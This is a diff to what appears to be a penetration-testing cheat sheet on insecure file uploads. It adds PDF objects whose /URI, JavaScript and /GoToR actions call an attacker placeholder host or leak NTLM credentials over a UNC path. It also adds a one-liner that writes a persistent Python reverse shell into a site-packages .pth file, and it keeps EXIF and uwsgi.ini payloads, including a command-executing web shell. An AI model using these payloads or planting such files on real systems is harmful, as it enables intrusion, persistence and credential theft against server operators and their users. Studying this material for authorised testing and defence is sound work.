@@ -11,6 +11,7 @@
     * [Filename Vulnerabilities](#filename-vulnerabilities)
     * [Picture Compression](#picture-compression)
     * [Picture Metadata](#picture-metadata)
+    * [PDF Payloads](#pdf-payloads)
     * [Configuration Files](#configuration-files)
     * [CVE - ImageMagick](#cve---imagemagick)
     * [CVE - FFMpeg HLS](#cve---ffmpeg-hls)
@@ -21,6 +22,7 @@
 
 * [almandin/fuxploiderFuxploider](https://github.com/almandin/fuxploider) - File upload vulnerability scanner and exploitation tool.
 * [Burp/Upload Scanner](https://portswigger.net/bappstore/b2244cbb6953442cb3c82fa0a0d908fa) -  HTTP file upload scanner for Burp Proxy.
+* [jonaslejon/malicious-pdf](https://github.com/jonaslejon/malicious-pdf) - Generate malicious PDF files to test callbacks, SSRF, XXE and NTLM leaks in PDF parsers.
 * [ZAP/FileUpload](https://www.zaproxy.org/blog/2021-08-20-zap-fileupload-addon/) -  OWASP ZAP add-on for finding vulnerabilities in File Upload functionality.
 
 ## Methodology
@@ -162,7 +164,7 @@ PHP web shells don't always have the `<?php` tag, here are some alternatives:
 * The `<?=` is shorthand syntax in PHP for outputting values. It is equivalent to using `<?php echo`.
 
     ```php
-    <?=`$_GET[0]`?>
+    <?=`id`?>
     ```
 
 ### Filename Vulnerabilities
@@ -198,6 +200,49 @@ Create a custom picture and insert exif tag with `exiftool`. A list of multiple 
 convert -size 110x110 xc:white payload.jpg
 exiftool -Copyright="PayloadsAllTheThings" -Artist="Pentest" -ImageUniqueID="Example" payload.jpg
 exiftool -Comment="<?php echo 'Command:'; if($_POST){system($_POST['cmd']);} __halt_compiler();" img.jpg
+```
+
+### PDF Payloads
+
+Upload endpoints commonly accept PDF files and then parse them server-side with a converter, a thumbnail generator or a text extractor such as PDFBox, iText, PDF.js or Ghostscript. Several PDF features perform a network request or a file access when the document is opened, which turns the upload form into an SSRF, an NTLM credential leak or a blind callback.
+
+Request a URL when the document is opened, using an automatic `/URI` action.
+
+```ps1
+5 0 obj
+  << /Type /Action
+     /S /URI
+     /URI (http://[ATTACKER.DOMAIN.TLD]/callback)
+  >>
+endobj
+```
+
+Reach the same callback through the JavaScript engine with an `/OpenAction`.
+
+```ps1
+%PDF-1.7
+1 0 obj
+<</Pages 1 0 R /OpenAction 2 0 R>>
+2 0 obj
+<</S /JavaScript /JS (
+this.getURL("http://[ATTACKER.DOMAIN.TLD]/callback")
+)>> trailer <</Root 1 0 R>>
+```
+
+Leak NTLM credentials from a Windows host by pointing a remote `/GoToR` action at a UNC path.
+
+```ps1
+<< /Type /Action
+   /S /GoToR
+   /F << /Type /FileSpec /F (\\\\10.10.10.10\\share\\test.pdf) /V true >>
+   /D [0 /Fit]
+>>
+```
+
+To generate a broader set of test files at once, covering these actions as well as XXE, XFA and FormCalc exfiltration variants, use [jonaslejon/malicious-pdf](https://github.com/jonaslejon/malicious-pdf) with a Burp Collaborator or interact.sh URL.
+
+```ps1
+python3 malicious-pdf.py http://[ATTACKER.DOMAIN.TLD]
 ```
 
 ### Configuration Files
@@ -244,11 +289,11 @@ Example of a malicious `uwsgi.ini` file:
 ; read from a symbol
 foo = @(sym://uwsgi_funny_function)
 ; read from binary appended data
-bar = @(data://[REDACTED])
+bar = @(data://[ATTACKER.DOMAIN.TLD])
 ; read from http
-test = @(http://[REDACTED])
+test = @(http://[ATTACKER.DOMAIN.TLD])
 ; read from a file descriptor
-content = @(fd://[REDACTED])
+content = @(fd://[ATTACKER.DOMAIN.TLD])
 ; read from a process stdout
 body = @(exec://whoami)
 ; call a function returning a char *
@@ -278,6 +323,31 @@ Alternatively you may be able to upload a JSON file with a custom scripts, try t
         ]
     }
     ```
+
+#### Python Path File
+
+When a `.pth` file is placed in a directory like `site-packages` or `dist-packages`, Python's `site` initialization logic processes it during interpreter startup.
+
+> An executable line in a .pth file is run at every Python startup, regardless of whether a particular module is actually going to be used. - [Site-specific configuration hook](https://docs.python.org/3/library/site.html)
+
+Dropping a malicious `.pth` file into a globally loaded package directory can give an attacker repeated code execution without modifying the target application's source code. Any Python program that starts in that environment may trigger the payload.
+
+Default locations for globally loaded package directories can be extracted using `python3 -m site`. Typical locations include:
+
+```py
+/usr/lib/pythonX.Y/site-packages/
+/usr/local/lib/pythonX.Y/dist-packages/
+
+# home location
+/root
+/home/$USER
+```
+
+Example of malicious use, this will create a reverse shell that will connect back to the attacker's machine every time a Python process starts in that environment.:
+
+```bash
+echo 'import socket,os,pty;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.10.10.10",4242));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);pty.spawn("/bin/sh")' > /usr/local/lib/python3.6/site-packages/persistence.pth
+```
 
 ### CVE - ImageMagick
 
@@ -367,21 +437,24 @@ More payloads in the folder `CVE FFmpeg HLS/`.
 
 ## References
 
-* [A New Vector For “Dirty” Arbitrary File Write to RCE - Doyensec - Maxence Schmitt and Lorenzo Stella - 28 Feb 2023](https://web.archive.org/web/20230228140105/https://blog.doyensec.com/2023/02/28/new-vector-for-dirty-arbitrary-file-write-2-rce.html)
-* [Arbitrary File Upload Tricks In Java - pyn3rd - 2022-05-07](https://web.archive.org/web/20220601101409/https://pyn3rd.github.io/2022/05/07/Arbitrary-File-Upload-Tricks-In-Java/)
+* [A New Vector For “Dirty” Arbitrary File Write to RCE - Maxence Schmitt and Lorenzo Stella - February 28, 2023](https://web.archive.org/web/20230228140105/https://blog.doyensec.com/2023/02/28/new-vector-for-dirty-arbitrary-file-write-2-rce.html)
+* [Analysis of Python's .pth files as a persistence mechanism - @malmoeb - January 14, 2025](https://web.archive.org/web/20250218083206/https://dfir.ch/posts/publish_python_pth_extension/)
+* [Arbitrary File Upload Tricks In Java - pyn3rd - May 7, 2022](https://web.archive.org/web/20220601101409/https://pyn3rd.github.io/2022/05/07/Arbitrary-File-Upload-Tricks-In-Java/)
 * [Attacking Webservers Via .htaccess - Eldar Marcussen - May 17, 2011](https://web.archive.org/web/20200203171034/https://www.justanotherhacker.com:80/2011/05/htaccess-based-attacks.html)
 * [BookFresh Tricky File Upload Bypass to RCE - Ahmed Aboul-Ela - November 29, 2014](http://web.archive.org/web/20141231210005/https://secgeek.net/bookfresh-vulnerability/)
 * [Bulletproof Jpegs Generator - Damien Cauquil (@virtualabs) - April 9, 2012](https://web.archive.org/web/20130606125954/http://www.virtualabs.fr/Nasty-bulletproof-Jpegs-l)
-* [Encoding Web Shells in PNG IDAT chunks - phil - 04-06-2012](https://web.archive.org/web/20120610205435/http://www.idontplaydarts.com:80/2012/06/encoding-web-shells-in-png-idat-chunks)
-* [File Upload - HackTricks - 20/7/2024](https://web.archive.org/web/20241230150546/https://book.hacktricks.xyz/pentesting-web/file-upload)
+* [Encoding Web Shells in PNG IDAT chunks - phil - April 6, 2012](https://web.archive.org/web/20120610205435/http://www.idontplaydarts.com:80/2012/06/encoding-web-shells-in-png-idat-chunks)
+* [File Upload - HackTricks - July 20, 2024](https://web.archive.org/web/20241230150546/https://book.hacktricks.xyz/pentesting-web/file-upload)
 * [File Upload and PHP on IIS: >=? and <=* and "=. - Soroush Dalili (@irsdl) - July 23, 2014](https://web.archive.org/web/20231003035528/https://soroush.me/blog/2014/07/file-upload-and-php-on-iis-wildcards/)
 * [File Upload restrictions bypass - Haboob Team - July 24, 2018](https://web.archive.org/web/20180724174319/https://www.exploit-db.com/docs/english/45074-file-upload-restrictions-bypass.pdf)
-* [IIS - SOAP - Navigating The Shadows - 0xbad53c - 19/5/2024](https://web.archive.org/web/20220404084558/https://red.0xbad53c.com/red-team-operations/initial-access/webshells/iis-soap)
-* [Injection points in popular image formats - Daniel Kalinowski‌‌ - Nov 8, 2019](https://web.archive.org/web/20191130061135/https://blog.isec.pl/injection-points-in-popular-image-formats/)
+* [IIS - SOAP - Navigating The Shadows - 0xbad53c - May 19, 2024](https://web.archive.org/web/20220404084558/https://red.0xbad53c.com/red-team-operations/initial-access/webshells/iis-soap)
+* [Injection points in popular image formats - Daniel Kalinowski‌‌ - November 8, 2019](https://web.archive.org/web/20191130061135/https://blog.isec.pl/injection-points-in-popular-image-formats/)
+* [Insecure features in PDFs - Vladislav Mladenov - January 17, 2021](https://web-in-security.blogspot.com/2021/01/insecure-features-in-pdfs.html)
 * [Insomnihack Teaser 2019 / l33t-hoster - Ian Bouchard (@Corb3nik) - January 20, 2019](https://web.archive.org/web/20190125123231/http://corb3nik.github.io:80/blog/insomnihack-teaser-2019/l33t-hoster)
 * [Inyección de código en imágenes subidas y tratadas con PHP-GD - hackplayers - March 22, 2020](https://web.archive.org/web/20260219153035/https://www.hackplayers.com/2020/03/inyeccion-de-codigo-en-imagenes-php-gd.html)
-* [La PNG qui se prenait pour du PHP - Philippe Paget (@PagetPhil) - February, 23 2014](https://web.archive.org/web/20140416083530/http://phil242.wordpress.com/2014/02/23/la-png-qui-se-prenait-pour-du-php/)
-* [More Ghostscript Issues: Should we disable PS coders in policy.xml by default? - Tavis Ormandy - 21 Aug 2018](https://web.archive.org/web/20180821130209/http://openwall.com/lists/oss-security/2018/08/21/2)
+* [La PNG qui se prenait pour du PHP - Philippe Paget (@PagetPhil) - February 23, 2014](https://web.archive.org/web/20140416083530/http://phil242.wordpress.com/2014/02/23/la-png-qui-se-prenait-pour-du-php/)
+* [More Ghostscript Issues: Should we disable PS coders in policy.xml by default? - Tavis Ormandy - August 21, 2018](https://web.archive.org/web/20180821130209/http://openwall.com/lists/oss-security/2018/08/21/2)
 * [PHDays - Attacks on video converters:a year later - Emil Lerner, Pavel Cheremushkin - December 20, 2017](https://docs.google.com/presentation/d/1yqWy_aE3dQNXAhW8kxMxRqtP7qMHaIfMzUDpEqFneos/edit#slide=id.p)
+* [Portable Data exFiltration: XSS for PDFs - Gareth Heyes - December 10, 2020](https://portswigger.net/research/portable-data-exfiltration)
 * [Protection from Unrestricted File Upload Vulnerability - Narendra Shinde - October 22, 2015](https://web.archive.org/web/20200812181326/https://blog.qualys.com/securitylabs/2015/10/22/unrestricted-file-upload-vulnerability)
 * [The .phpt File Structure - PHP Internals Book - October 18, 2017](https://web.archive.org/web/20260218185252/https://www.phpinternalsbook.com/tests/phpt_file_structure.html)
